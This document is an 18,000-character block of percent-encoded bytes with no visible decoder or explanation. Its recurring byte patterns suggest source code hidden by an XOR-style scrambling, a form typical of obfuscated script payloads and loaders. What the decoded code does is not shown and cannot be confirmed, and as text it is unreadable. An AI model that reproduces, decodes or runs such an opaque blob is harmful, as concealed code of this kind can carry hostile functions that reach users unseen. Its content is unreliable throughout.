d%6c%6d%1d%3f%3c%3f%1e%24%65%69%6b%21%1a%78%72%1d%70%78%6c%65%1a%35%3a%34%1f%24%60%69%70%64%21%1c%7a%7e%16%72%79%6b%28%6b%64%60%68%74%60%65%77%2e%20%25%6c%6a%60%2f%2a%2b%1f%79%0d%0c%16%19%17%1f%1a%1c%16%1d%76%68%60%65%6b%4d%6d%25%62%6e%63%7b%70%48%68%71%72%28%69%65%6b%27%23%63%6b%71%6b%75%67%2d%6a%62%66%70%64%74%25%21%38%0f%09%1c%1e%1a%16%19%17%1f%1a%70%78%7a%1c%7a%0f%08%1a%16%19%17%1f%1a%1c%16%1d%1c%60%75%61%6d%7a%19%63%6e%65%60%5b%60%72%68%6c%72%4b%64%64%6c%27%24%64%7a%71%6c%72%3a%2f%2b%6b%6d%66%74%66%66%62%62%72%64%2e%63%6b%65%27%20%3a%09%0a%16%1d%1c%1f%1c%1e%1a%16%19%17%72%62%63%63%62%2e%6f%6d%6a%7d%6c%6e%63%6b%28%6b%64%70%70%60%68%6a%45%62%6d%2f%28%3f%0f%00%1d%1c%1f%1c%1e%1a%16%19%17%1f%77%64%69%68%63%48%6e%73%76%69%6b%6a%64%1a%3f%16%6f%67%76%1c%73%62%69%6c%68%2d%4a%68%69%7a%67%71%24%74%6d%6a%62%66%44%6e%2b%33%0e%0a%1f%1c%1e%1a%16%19%17%1f%1a%1c%61%67%1c%27%69%65%7d%41%65%17%25%20%1c%6a%73%6f%4a%67%79%2d%16%7c%04%09%1a%1c%16%1d%1c%1f%1c%1e%1a%16%19%17%72%62%63%63%62%4b%6d%71%72%65%64%64%6c%2d%67%6d%64%67%6b%66%77%70%61%2e%7c%04%09%1a%1c%16%1d%1c%1f%1c%1e%1a%16%19%17%1f%1a%60%78%6e%3a%1f%79%1e%67%62%62%68%71%4f%67%71%70%3a%1f%79%1e%5f%63%62%70%48%66%2e%78%66%6c%6b%63%63%61%2e%28%24%2e%63%28%16%24%25%28%2e%72%74%61%6a%2f%28%59%3a%16%61%72%6c%49%65%7d%24%77%6c%6f%6e%63%6b%66%24%2e%2f%2f%63%22%19%2e%26%2d%2e%7a%73%6b%6c%24%29%1a%75%19%74%0c%0c%1c%16%1d%1c%1f%1c%1e%1a%16%19%17%1f%79%2b%33%0e%0a%1f%1c%1e%1a%16%19%17%1f%1a%1c%75%0e%0a%1f%1c%1e%1a%16%19%17%1f%1a%1c%69%74%63%68%70%1e%77%6e%66%62%60%4d%6e%7b%71%63%6d%61%65%28%62%68%68%63%22%77%78%69%2b%3a%0f%08%1a%16%19%17%1f%1a%1c%16%1d%1c%75%6b%62%61%67%42%63%2d%6a%68%69%7a%24%28%39%0d%0c%16%19%17%1f%1a%1c%16%1d%7f%1f%61%61%76%6b%61%17%27%61%2b%16%78%0f%09%1c%1e%1a%16%19%17%1f%1a%1c%16%71%6b%73%68%65%41%62%2b%7b%64%72%70%4b%6c%6e%73%67%6c%76%16%3a%17%21%e4%9a%96%ec%b4%8e%1c%47%65%6f%66%63%1f%69%67%65%76%70%60%72%1e%49%46%45%31%1f%24%1c%23%1d%70%68%70%6a%61%33%0a%01%1f%1a%1c%16%1d%1c%1f%1c%7d%09%00%19%17%1f%1a%1c%16%7e%0f%09%1c%1e%1a%16%19%17%2e%2b%1c%38%2f%1c%4c%31%55%32%16%28%17%47%4e%51%16%25%4f%74%63%72%1a%4e%4d%5a%2d%6c%71%16%65%63%6d%7b%61%1a%60%6e%62%60%1a%60%61%6d%63%6a%63%69%2d%05%0f%17%1f%1a%1c%16%1d%67%6b%71%65%1a%61%63%17%27%76%7b%66%66%1c%3c%3f%3d%1a%28%6a%3a%74%32%22%16%79%78%1f%70%79%6a%6d%19%34%3c%39%1c%28%65%68%72%22%1e%7e%72%19%7c%71%6e%2e%61%6f%61%6b%77%62%61%7b%21%2e%2d%69%31%7d%35%25%28%2b%1e%7f%05%0f%17%1f%1a%1c%16%1d%1c%1f%76%69%66%6d%68%4c%6b%28%61%62%62%71%72%48%69%77%7a%2b%68%63%66%24%2f%62%61%73%6b%74%61%25%69%63%60%7d%67%78%24%2b%3a%0f%08%1a%16%19%17%1f%1a%1c%16%71%72%78%1c%7b%09%00%19%17%1f%1a%1c%16%1d%1c%1f%1c%61%73%69%6e%7b%1f%6e%6d%69%61%51%62%72%69%6a%7a%48%65%62%61%24%28%65%70%73%6c%73%3c%27%28%61%72%66%67%62%6a%76%71%2e%6c%61%7a%27%20%3a%09%0a%16%1d%1c%1f%1c%1e%1a%16%19%17%68%60%1c%2e%74%6b%6d%60%6f%73%24%41%63%72%1a%26%2c%1d%44%6b%71%2c%6d%7b%54%7c%6f%6a%6d%78%71%67%63%24%29%2d%16%7c%04%09%1a%1c%16%1d%1c%1f%1c%1e%1a%16%19%17%67%6e%71%41%6f%71%73%63%6c%67%6d%19%34%1f%68%67%7f%1d%44%6b%71%26%2d%33%0a%01%1f%1a%1c%16%1d%1c%1f%1c%1e%1a%16%19%6f%6b%77%4b%64%70%70%60%6e%63%61%24%6d%66%60%66%51%67%76%72%62%67%26%71%78%6d%20%3a%09%0a%16%1d%1c%1f%1c%1e%1a%16%19%17%1f%1a%64%62%70%4b%6d%71%72%65%64%64%6c%2d%65%70%7a%62%61%67%4f%65%66%61%66%2f%75%6d%60%6d%6c%47%6b%2b%3b%09%00%19%17%1f%1a%1c%16%1d%1c%1f%1c%1e%1a%6e%6d%7a%48%68%71%7a%62%6e%62%67%2c%6b%64%21%4f%6b%77%2e%4d%77%67%6d%70%73%28%45%46%45%48%40%47%5b%51%5d%4f%43%50%57%4d%45%23%1f%22%2b%16%3e%3e%1f%76%69%66%6d%68%4c%6b%28%6c%62%62%7b%27%2b%29%3f%05%0f%17%1f%1a%1c%16%1d%1c%1f%1c%1e%79%16%62%63%72%61%1c%61%67%1c%27%76%69%66%6d%68%4c%6b%28%61%69%6f%4c%6b%63%79%56%71%69%6c%27%23%63%66%6d%68%68%61%61%76%61%68%65%2e%70%6e%6a%2f%63%6f%6c%6a%61%24%6a%67%64%63%77%78%69%25%28%2b%1e%7f%05%0f%17%1f%1a%1c%16%1d%1c%1f%1c%1e%1a%16%73%60%63%61%6d%4d%69%2e%72%72%63%1a%35%19%7c%71%6e%39%05%0b%1c%1f%1c%1e%1a%16%19%17%1f%1a%1c%16%77%6b%63%67%6f%41%62%2b%67%6b%65%7b%2e%2a%39%0c%0a%1e%1a%16%19%17%1f%1a%1c%16%1d%7f%0c%0a%1e%1a%16%19%17%1f%1a%1c%75%1d%61%60%70%63%62%16%21%6c%28%1a%79%05%0b%1c%1f%1c%1e%1a%16%19%17%1f%1a%70%61%71%68%64%47%6a%28%7a%62%7f%73%47%6d%64%71%67%6d%70%1e%39%16%27%e9%99%9a%ed%be%8c%1c%46%63%67%65%62%19%64%64%69%77%7a%62%72%1f%4f%33%51%3e%3f%17%21%1a%29%16%71%6b%73%68%65%3f%05%0f%17%1f%1a%1c%16%1d%1c%1f%7f%0d%0c%16%19%17%1f%1a%1c%75%0e%0a%1f%1c%1e%1a%16%19%26%2e%1a%31%24%1d%47%6c%62%65%66%16%28%17%48%60%72%69%6e%67%1f%24%4a%65%64%60%7a%74%68%65%16%6b%63%6b%63%6c%1a%7a%66%65%6f%65%1c%7a%76%6e%66%65%75%1a%62%6e%69%71%65%72%71%1d%63%6f%63%1e%6a%7d%6b%20%0c%0c%1c%16%1d%1c%1f%1c%65%6e%7b%62%17%7a%09%0a%16%1d%1c%1f%1c%1e%1a%16%6e%6d%71%65%6f%6d%46%68%2d%61%6a%65%7b%74%43%68%77%70%24%62%60%63%24%27%65%6b%75%60%75%61%2f%66%69%63%78%67%70%23%21%3c%04%09%1a%1c%16%1d%1c%1f%1c%1e%6d%6c%77%68%6c%61%47%62%2f%71%71%61%1e%39%16%72%79%6b%3f%0f%00%1d%1c%1f%1c%1e%1a%75%0a%01%1f%1a%1c%16%7e%0f%09%0f%08%1a%16%19%17%65%71%6e%6b%71%6b%6e%6e%1e%62%61%60%6f%6b%6d%65%6e%71%43%62%70%69%70%6d%47%7c%73%76%6d%64%70%24%28%1c%7b%09%00%19%17%1f%1a%1c%16%61%6d%62%77%6d%61%64%75%25%70%71%67%78%7a%51%64%68%65%67%7a%68%79%40%6e%68%2e%24%2e%72%72%74%29%68%75%65%2b%1a%2e%7a%77%2f%62%63%70%66%2f%2e%25%65%6b%72%4d%62%61%67%24%65%6e%16%3a%35%1f%7f%0f%00%1d%1c%1f%1c%1e%1a%16%19%6c%6b%28%61%62%62%71%72%48%69%77%7a%2b%7b%6e%63%65%62%66%24%26%63%63%76%61%73%6c%26%2e%1c%6d%69%2e%63%63%72%65%7b%62%7b%2d%6f%67%71%1d%3f%3c%3f%1e%67%7d%77%79%64%68%70%46%69%63%78%6b%6c%63%43%62%70%28%3f%0f%00%1d%1c%1f%1c%1e%1a%75%2e%32%0c%0c%1c%16%1d%1c%7c%0f%08%09%00%19%17%1f%1a%1c%16%1d%1c%1f%1c%1e%1a%16%19%17%1f%2b%2d%16%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%09%00%19%17%1f%1a%2d%27%1d%33%2d%1c%4b%4b%44%43%40%46%51%52%49%50%4b%1f%52%45%49%47%55%4c%1f%43%4b%5a%45%57%41%1c%24%1a%46%48%47%2c%51%4c%16%56%4c%43%43%52%41%16%46%47%4a%09%0a%16%1d%1c%1f%2d%2f%1a%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%0f%00%1d%1c%1f%1c%1e%1a%16%19%26%2e%1a%56%6d%73%71%68%1c%41%4a%43%19%69%60%73%63%69%6f%1c%63%6b%1e%66%69%6d%68%6c%1a%5a%41%4d%1c%68%6e%69%09%00%19%17%1f%1a%61%67%6f%71%73%1c%43%51%58%57%4c%4d%56%5d%49%4d%4c%5e%56%45%54%5b%4e%46%4d%1a%3f%16%23%33%2d%33%2c%35%3a%27%32%0c%0c%1c%16%1d%1c%2e%2d%1e%4c%6d%65%68%1f%6f%67%65%76%6e%62%77%6a%65%64%19%67%6e%6a%2f%7d%6d%3a%1f%33%30%1a%60%66%64%1f%22%60%69%69%63%6c%1c%6d%6d%62%6e%6b%64%76%6b%63%2a%0f%09%1c%1e%1a%16%64%66%6d%77%70%16%56%4c%43%43%52%41%57%4b%46%53%4d%46%57%4a%4e%53%47%50%50%49%4d%17%3c%1a%33%38%1d%2a%1f%36%2e%1a%20%19%3d%2f%1a%2a%16%32%2c%2f%2c%3b%09%00%0a%01%1f%1a%1c%16%67%77%6d%61%72%6d%67%6b%17%62%6e%6d%7b%66%57%6f%60%61%76%6d%4a%66%63%65%68%2e%2a%1c%7a%0f%08%1a%16%19%17%1f%1a%61%67%6f%71%73%1c%6d%6b%6a%66%63%1f%39%1c%6a%6c%61%74%6f%65%68%7a%2b%6e%64%76%47%62%66%6f%64%6e%72%44%71%4e%6b%27%23%77%66%61%63%73%67%4d%6b%6a%66%63%26%2d%39%05%0b%1c%1f%1c%1e%1a%16%6e%6d%1f%22%6f%67%61%63%6b%2b%1e%69%67%65%68%6b%28%61%62%62%71%72%48%69%77%7a%2b%79%64%69%6d%7c%66%24%26%71%66%6b%7f%20%20%3a%09%0a%16%1d%1c%1f%7f%0d%0c%05%0f%17%1f%1a%1c%6c%76%6e%62%70%69%6b%64%19%68%6f%6a%68%71%53%67%6c%6d%72%61%4b%68%65%65%6d%65%2e%60%66%66%2b%1e%7f%05%0f%17%1f%1a%1c%16%1d%6b%65%1c%26%25%6b%63%6e%1f%7e%78%16%71%7b%6f%67%6f%60%16%64%6d%66%1a%23%35%3e%1c%21%6d%60%6c%6d%64%7b%21%2d%1c%78%66%70%74%72%6c%3f%05%0f%04%09%1a%1c%16%1d%1c%1f%6b%64%1a%2e%64%6d%66%28%6f%69%73%73%74%67%65%2d%16%7c%04%09%1a%1c%16%1d%1c%1f%1c%1e%67%67%6b%7a%73%1a%6f%79%1d%3f%1f%60%6f%67%7d%6a%6c%6d%76%2e%6f%66%70%44%68%65%69%6d%6b%7b%41%7d%4b%6a%25%25%6c%63%70%75%7d%62%6c%53%61%74%7a%24%2b%3a%0f%08%1a%16%19%17%1f%1a%1c%16%6a%66%1f%24%6d%75%21%19%64%70%28%70%6d%75%70%42%6d%6c%76%6d%6b%7b%1f%39%1c%6b%67%65%2d%6f%61%74%79%72%6c%64%3f%0f%00%1d%1c%1f%1c%1e%1a%75%0a%01%0c%0c%1c%16%1d%1c%1f%1c%63%6b%64%74%7b%1f%77%67%7a%49%6b%6d%69%1e%39%16%21%60%63%2e%1c%7d%73%68%28%1c%3d%38%16%7c%04%09%1a%1c%16%1d%1c%1f%1c%1e%67%67%6b%7a%73%1a%67%62%1d%3f%1f%60%6f%67%7d%6a%6c%6d%76%2e%6f%66%70%44%68%65%69%6d%6b%7b%41%7d%4b%6a%25%6b%63%2b%3b%09%00%19%17%1f%1a%1c%16%1d%1c%68%66%1e%22%29%62%63%28%1a%72%6d%71%77%71%6e%3b%09%00%19%17%1f%1a%1c%16%1d%1c%68%66%1e%22%7d%77%63%1f%20%26%16%76%72%6b%2e%72%74%61%6a%2f%28%1a%23%35%3e%1c%21%22%29%1a%73%0a%01%1f%1a%1c%16%1d%1c%1f%1c%1e%1a%6d%6d%25%67%74%67%6c%1d%3f%1f%77%70%6e%24%75%79%68%69%24%21%38%0f%09%1c%1e%1a%16%19%17%1f%1a%1c%16%66%68%2d%71%72%7d%62%62%25%63%6d%71%66%69%63%78%1c%3d%1a%28%63%63%64%72%22%33%0e%0a%1f%1c%1e%1a%16%19%17%1f%79%1c%6d%69%71%64%1c%7b%09%00%19%17%1f%1a%1c%16%1d%1c%1f%1c%65%6e%24%74%7b%78%6e%67%24%61%6b%72%6c%6a%65%71%19%34%1f%24%6e%67%6f%67%21%39%0d%0c%16%19%17%1f%1a%1c%16%1d%7f%0c%0a%1e%1a%16%19%17%1f%79%39%05%0b%1c%1f%1c%1e%1a%16%74%6c%73%4e%6b%64%68%24%26%6e%61%70%49%69%62%26%2e%1c%6b%67%65%2d%63%6e%6f%5d%77%63%28%3f%0f%00%1d%1c%1f%1c%1e%1a%7b%62%7b%4b%6d%6e%63%25%25%6d%63%74%53%69%20%23%1f%67%66%6f%2f%75%60%57%70%6e%21%3c%04%09%1a%1c%16%1d%1c%1f%71%65%76%42%6e%65%6a%22%25%64%62%76%53%65%27%2e%16%64%6d%66%28%70%6f%56%72%6b%2b%3b%09%00%19%17%1f%1a%1c%16%70%67%73%48%69%68%63%21%2e%6d%65%76%4c%63%25%2b%1c%63%60%6f%2b%6d%61%51%72%62%2a%39%0c%0a%0d%0c%16%19%17%1f%1a%1c%27%2c%1c%42%67%6b%1a%7c%62%79%72%6d%1c%49%4d%49%1f%62%61%74%7d%19%22%1f%64%63%7a%62%71%68%1c%6d%71%64%64%7c%6b%1a%6f%69%68%71%68%6f%61%6e%16%36%17%6a%65%68%61%1d%71%64%70%69%65%66%19%38%31%1a%6a%69%6e%0f%09%1c%1e%1a%16%19%17%62%6b%6e%7b%71%1c%71%67%6d%6b%7a%62%5d%64%74%1c%35%1d%24%62%66%67%28%69%69%67%55%61%72%7b%6a%6d%6d%1c%7a%7e%16%27%29%28%28%70%78%6a%6f%27%2b%3b%09%00%19%17%1f%1a%1c%16%6a%66%1f%24%70%61%65%68%7b%64%50%67%78%1d%26%25%1c%70%61%65%68%7b%64%50%67%78%1d%23%3c%3f%1e%47%5d%57%59%44%48%50%57%42%4c%4f%5d%54%41%58%54%40%4e%48%2b%16%78%0f%09%1c%1e%1a%16%19%17%1f%1a%61%67%6f%71%73%1c%6c%6b%7f%19%34%1f%46%63%7a%66%2e%6d%6d%77%22%21%3c%04%09%1a%1c%16%1d%1c%1f%1c%1e%67%67%6b%7a%73%1a%68%69%70%70%52%64%6f%73%64%19%34%1f%6a%63%78%70%67%48%6e%72%22%62%68%6a%60%6e%51%7a%6c%72%60%65%65%28%6f%62%7b%48%76%67%65%25%25%62%64%65%68%7e%75%7d%5e%6e%63%7b%71%5d%74%6c%62%65%7a%62%56%6d%6b%70%61%67%25%28%1c%7a%7e%16%27%27%21%2e%1c%39%2d%2b%3a%0f%08%1a%16%19%17%1f%1a%1c%16%60%6d%6d%71%72%1a%62%66%7a%73%50%67%78%1d%3f%1f%68%6f%67%69%6d%5a%73%6b%72%69%64%67%2d%65%65%76%41%75%6c%6c%22%25%6b%65%67%6d%74%72%70%57%6d%68%72%76%5d%7d%6d%60%60%70%65%5b%7c%62%79%26%2d%1c%72%79%1c%21%22%3b%09%00%0a%01%1f%1a%1c%16%1d%1c%1f%1c%2f%2b%16%4a%7c%6d%67%77%62%1d%6a%68%69%61%1a%68%62%63%74%69%1c%66%66%72%6d%63%66%1a%7a%66%64%6f%6d%68%16%76%6e%73%77%6b%1a%7c%62%79%72%6d%1c%61%6f%6b%2b%1c%61%76%69%72%17%72%71%60%69%65%1c%6b%67%77%65%7a%19%38%31%1a%6a%69%6e%0f%09%1c%1e%1a%16%19%17%1f%1a%6b%6c%1d%24%6b%63%73%76%5c%62%79%1f%25%3f%35%1d%72%64%6f%6f%76%6d%53%6c%71%1a%78%72%1d%24%6d%6d%77%1a%25%19%63%60%77%70%5b%65%6d%76%6e%29%1a%34%3a%17%54%4a%40%49%51%47%5e%4e%4f%56%41%43%56%48%48%50%4d%53%56%40%48%29%1a%73%0a%01%1f%1a%1c%16%1d%1c%1f%1c%1e%1a%6b%68%65%72%76%1c%65%6c%60%60%68%52%6d%7a%6d%6c%1f%39%1c%6a%6c%61%74%6f%65%68%7a%2b%6e%64%76%47%62%66%6f%64%6e%72%44%71%4e%6b%27%23%77%66%61%63%73%67%4d%6b%6a%66%63%53%6d%70%62%66%25%28%39%0d%0c%16%19%17%1f%1a%1c%16%1d%1c%1f%61%6f%68%7b%75%17%6c%6b%60%69%69%40%64%71%63%1a%35%19%6b%6e%67%77%65%66%6e%73%2e%67%61%7a%42%63%64%69%67%64%71%42%78%4b%62%22%2f%72%67%63%65%70%6d%4e%6d%63%63%6a%46%6d%74%6a%26%2d%39%05%0b%1c%1f%1c%1e%1a%16%19%17%1f%1a%61%67%6f%71%73%1c%62%6e%48%75%65%1f%39%1c%6a%6c%61%74%6f%65%68%7a%2b%6e%64%76%47%62%66%6f%64%6e%72%44%71%4e%6b%27%23%77%66%61%63%73%67%42%6b%7f%6b%63%6e%65%60%48%71%6e%26%2b%3b%09%00%19%17%1f%1a%1c%16%1d%1c%1f%1c%63%6b%64%74%7b%1f%69%6d%6a%62%68%1f%3f%1e%66%67%64%7c%6c%61%6e%7a%2f%65%64%70%45%6e%6d%6a%6c%6d%76%42%71%4a%60%27%25%75%6a%6a%66%7b%64%49%6d%6a%62%68%26%2b%3b%09%00%0a%01%1f%1a%1c%16%1d%1c%1f%1c%1e%1a%61%63%17%27%69%6d%6a%62%68%53%6b%72%6e%6d%2e%17%6c%6b%60%69%69%50%68%70%6a%61%24%75%6c%77%76%41%67%6f%70%64%6e%72%1a%35%19%57%53%61%72%7b%66%60%68%63%1e%47%6e%62%65%77%56%56%24%62%6c%6a%1c%74%26%73%77%6c%6c%6b%70%6d%57%67%71%7f%21%5a%33%0a%01%1f%1a%1c%16%1d%1c%1f%1c%1e%1a%61%63%17%27%69%6d%6a%62%68%43%67%73%67%16%23%2d%1f%67%66%6f%2f%77%6f%60%61%76%6d%4b%66%73%61%2b%16%6e%6d%63%63%6a%46%6d%74%6a%2d%76%67%7e%71%41%6e%6e%72%61%64%75%17%3c%1a%61%6c%64%2e%74%6c%62%65%7a%62%45%6e%76%67%33%0e%0a%1f%1c%1e%1a%16%19%17%1f%1a%1c%61%67%1c%27%60%6a%44%7a%6b%17%25%20%1c%6b%67%65%2d%63%6e%6f%5d%77%63%28%1a%60%62%43%70%6d%2e%66%74%6d%63%17%3c%1a%61%6c%64%2e%60%6c%6b%51%78%6d%25%73%74%6b%65%25%2b%3a%0f%08%1a%16%19%17%1f%1a%1c%16%1d%1c%68%66%1e%22%65%68%6b%60%6e%2b%16%6e%6d%63%63%6a%28%6b%6d%68%72%77%48%61%70%70%2d%63%62%66%2e%20%7a%67%6b%75%2f%2a%39%0c%0a%0d%0c%16%19%17%1f%1a%1c%16%1d%1c%1f%2d%2f%1a%5b%6e%64%6f%65%6e%16%74%63%6a%70%75%1a%7a%66%64%6f%6d%68%16%71%67%71%63%6b%62%61%77%17%25%1a%76%6d%73%71%68%1c%79%65%64%60%17%63%6d%70%69%6e%6c%68%68%6b%65%64%0a%01%1f%1a%1c%16%1d%1c%1f%1c%1e%1a%62%68%6a%60%6e%51%7a%6c%72%60%65%65%28%7b%62%7b%48%76%67%65%25%25%62%64%65%68%7e%75%7d%5e%6e%63%7b%71%5d%74%6c%62%65%7a%62%56%6d%6b%70%61%67%25%2b%1c%53%76%78%6e%65%66%22%6e%67%74%2b%28%39%0d%0c%16%19%17%1f%1a%1c%16%1d%1c%1f%68%6f%67%69%6d%5a%73%6b%72%69%64%67%2d%71%65%76%41%75%6c%6c%22%25%6b%65%67%6d%74%72%70%57%6d%68%72%76%5d%7d%6d%60%60%70%65%5b%7c%62%79%26%2e%1c%78%66%6f%6e%70%65%50%6d%77%20%3a%09%0a%16%1d%1c%1f%1c%1e%1a%16%7a%04%09%1a%1c%16%1d%1c%1f%7f%0d%0c%16%19%17%1f%79%0f%00%0e%0a%1f%1c%1e%1a%27%28%17%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%0f%09%1c%1e%1a%16%28%26%1f%34%2e%16%51%43%41%1c%55%56%49%4a%48%1f%20%1c%4a%53%4d%4f%40%4f%53%44%19%43%48%43%43%05%0b%1c%1f%1c%1e%2b%27%19%34%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%0e%0a%1f%1c%1e%1a%6c%72%65%62%76%6b%67%6f%1c%71%67%6c%66%6d%77%44%60%6d%6e%5a%62%62%72%24%29%1a%73%0a%01%1f%1a%1c%16%1d%1c%68%66%1e%22%29%77%68%76%4c%71%67%6f%40%60%70%61%1a%72%7d%17%73%7d%6c%6d%6c%66%1f%72%61%73%40%74%66%6d%46%63%7a%62%1c%20%3f%3d%1a%28%68%69%69%61%61%7a%23%1c%7b%78%1e%45%78%77%68%78%28%6b%7b%42%72%71%63%79%22%78%66%7e%49%77%6d%64%41%63%73%63%29%2d%16%7c%04%09%1a%1c%16%1d%1c%1f%1c%1e%69%69%6e%65%53%65%62%7b%46%68%2d%6b%6c%68%6d%77%4f%53%49%48%16%3e%1c%21%22%3b%09%00%19%17%1f%1a%1c%16%1d%1c%71%67%72%71%78%6b%32%0c%0c%1c%16%1d%1c%1f%1c%7d%09%00%0a%01%1f%1a%1c%16%1d%1c%62%6d%6c%77%7a%19%7b%60%64%4d%78%61%67%71%1c%3d%1a%53%27%49%4e%4e%43%28%29%1c%21%56%4f%4e%41%28%49%40%57%49%4d%51%22%2b%1c%20%57%46%48%59%53%57%22%22%1d%22%53%56%1e%44%41%46%5a%40%24%5f%33%0e%0a%1f%1c%1e%1a%16%19%6a%6e%68%71%7a%1d%63%75%63%69%6e%69%67%63%64%56%63%68%70%1c%3c%1c%5b%59%33%0a%01%0c%0c%1c%16%1d%1c%1f%1c%72%65%68%48%79%63%61%72%24%67%6d%71%47%61%67%6e%21%7b%1f%39%3e%16%78%0f%09%1c%1e%1a%16%19%17%1f%1a%6b%6c%1d%24%73%1c%3d%39%35%19%29%53%50%1c%48%4a%43%52%43%20%1a%2c%23%17%27%74%63%7f%4b%71%6e%6e%42%65%7a%66%25%53%50%1c%72%79%1c%71%63%77%4c%7b%68%65%43%65%70%69%58%22%53%56%1e%44%41%46%5a%40%24%5f%21%2a%1c%7a%0f%08%1a%16%19%17%1f%1a%1c%16%1d%1c%60%76%61%6d%62%66%69%6b%61%50%69%63%71%2d%6c%75%77%6e%21%29%53%50%1c%48%4a%43%52%43%20%2d%33%0a%01%1f%1a%1c%16%1d%1c%1f%1c%7d%1a%6d%6d%7a%64%1a%6b%6c%1d%24%40%72%70%65%71%2b%60%72%45%72%78%62%7b%27%72%61%73%40%74%66%6d%46%63%7a%62%59%73%5f%29%2d%16%7c%04%09%1a%1c%16%1d%1c%1f%1c%1e%1a%16%66%7d%60%6d%68%69%63%68%64%50%61%64%7b%2b%67%74%77%64%2e%71%2b%3a%0f%08%1a%16%19%17%1f%1a%1c%16%7e%0f%09%1c%1e%1a%16%19%17%7c%2d%39%05%0b%0f%09%1c%1e%1a%16%19%17%4e%64%6a%6d%60%70%2d%69%65%7d%7b%21%79%60%73%4a%7b%6c%6e%43%63%72%65%21%2b%6d%6e%74%47%69%60%64%27%69%1e%39%34%19%72%0c%0c%1c%16%1d%1c%1f%1c%1e%1a%6b%68%65%72%76%1c%7d%6d%1c%3c%1c%6b%28%7a%68%5c%6f%6a%67%78%40%63%72%67%26%2d%33%0a%01%1f%1a%1c%16%1d%1c%1f%1c%69%60%16%21%7c%6f%1a%23%35%3e%1c%21%50%54%24%16%23%2d%1f%71%6c%16%22%3f%3c%1c%20%47%47%4b%4d%48%43%22%16%27%26%1f%43%70%74%69%7e%25%68%77%43%78%73%63%78%24%70%65%7f%4f%7a%6e%68%40%69%71%63%5a%69%5d%2d%16%23%2d%1f%25%63%7c%62%6b%6b%63%60%6e%6d%55%68%61%77%2e%61%6f%61%6b%77%62%61%7b%21%7c%6f%2d%2b%16%78%0f%09%1c%1e%1a%16%19%17%1f%1a%1c%16%62%76%60%6b%6a%65%68%6d%6c%53%65%62%7b%2f%6c%74%71%66%22%7d%69%20%3a%09%0a%16%1d%1c%1f%1c%1e%1a%16%7a%04%09%1a%1c%16%1d%1c%1f%7f%29%3f%05%0f%04%09%1a%1c%16%1d%1c%1f%6b%64%1a%2e%26%68%75%65%6b%62%62%62%6b%67%52%65%68%74%25%68%68%61%62%76%60%64%71%26%65%6b%75%60%75%61%4f%69%6a%6e%53%63%60%2d%16%23%2d%1f%65%76%69%6a%68%60%62%6a%61%5a%66%69%72%28%68%6d%6f%65%73%64%1e%38%16%29%20%1f%7f%0f%00%1d%1c%1f%1c%1e%1a%16%19%68%62%76%6b%7c%66%4f%60%6b%6c%56%69%67%17%3c%1a%63%7c%62%6b%6b%63%60%6e%6d%55%68%61%77%59%26%5e%39%0c%0a%1e%1a%16%19%17%1f%79%0f%00%0e%0a%1f%1c%1e%1a%16%19%64%60%6d%6e%5a%62%62%72%47%6a%28%61%6b%65%64%74%44%5a%4e%48%1f%3f%1e%24%28%3c%04%09%1a%1c%16%1d%1c%1f%63%74%65%61%6d%68%61%6e%67%5a%62%62%72%2e%64%6b%78%42%68%62%62%24%7a%62%62%4d%63%6d%61%16%3a%35%1f%7f%0f%00%1d%1c%1f%1c%1e%1a%16%19%6a%6e%68%71%7a%1d%62%73%6e%1e%39%16%65%66%62%71%6f%6d%6f%70%2d%61%70%61%69%75%6c%44%6e%67%65%66%6e%73%24%27%64%7d%75%7b%6e%68%25%21%38%0f%09%1c%1e%1a%16%19%17%1f%1a%62%7a%6f%2e%62%68%61%77%7b%4b%68%6c%61%1c%35%1d%25%6c%63%69%68%25%75%68%61%29%62%7a%6f%25%1f%29%1e%22%7a%66%69%4d%65%6f%6d%1d%3f%3c%3f%1e%65%6b%75%60%75%61%4f%69%6a%6e%53%63%60%1a%37%19%2e%1f%65%61%7a%6a%76%64%25%1e%3c%16%20%2e%28%3f%0f%00%1d%1c%1f%1c%1e%1a%16%19%69%73%68%2e%7a%66%74%73%41%6f%68%7a%62%65%73%1a%3f%16%71%63%61%4e%61%69%6d%3c%04%09%1a%1c%16%1d%1c%1f%1c%1e%64%7a%6b%25%6e%68%61%62%6a%61%6a%1c%3d%1a%2e%2e%17%3c%38%1c%73%0e%0a%1f%1c%1e%1a%16%19%17%1f%1a%1c%69%60%70%68%76%65%49%69%6e%65%53%65%62%16%3e%1c%73%63%60%48%69%6a%6c%3a%09%0a%16%1d%1c%1f%1c%1e%1a%16%19%17%72%61%68%6d%60%70%64%60%4a%61%69%60%7c%64%1a%3f%16%23%43%4b%48%20%3f%05%0f%17%1f%1a%1c%16%1d%1c%1f%1c%1e%74%6d%6b%6b%64%74%4f%69%6a%6e%53%63%60%77%2e%2e%32%0c%0c%1c%16%1d%1c%1f%1c%1e%1a%16%19%79%64%68%60%6d%73%43%62%70%69%70%6d%55%68%61%47%6d%64%71%67%6d%70%26%2d%33%0a%01%1f%1a%1c%16%1d%1c%1f%1c%7d%3f%05%0f%17%1f%1a%1c%16%1d%1c%1f%6f%61%6d%64%55%68%61%77%47%62%2f%63%6f%6c%65%68%6a%44%6f%68%6e%60%2e%63%70%6d%2b%3b%09%00%19%17%1f%1a%1c%16%7e%2b%3a%0f%08%1a%16%19%17%7c%09%0a%05%0b%1c%1f%1c%1e%60%7d%6b%6a%73%6d%6d%64%1d%6d%6d%48%65%65%6f%72%6c%42%62%63%64%64%67%27%2b